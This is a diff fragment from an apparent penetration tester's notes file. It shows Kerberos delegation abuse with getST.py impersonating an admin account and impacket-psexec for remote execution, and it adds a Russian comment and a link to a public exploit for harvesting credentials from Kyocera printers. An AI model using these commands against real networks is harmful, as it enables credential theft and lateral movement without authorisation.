@@ -63,7 +63,8 @@ getST.py -spn cifs/sdotson.edu.stf -impersonate s_moses_admin 'edu.stf/EXPLORER$
 export KRB5CCNAME='s_moses_admin@cifs_sdotson.edu.stf@EDU.STF.ccache'       
 impacket-psexec -k -no-pass 'edu.stf/s_moses_admin@sdotson.edu.stf'  
 
-
+#принтеры keyorcera  получение кред
+https://github.com/ac3lives/kyocera-cve-2022-1026/blob/main/getKyoceraCreds.py
 
 
 # Exchange 
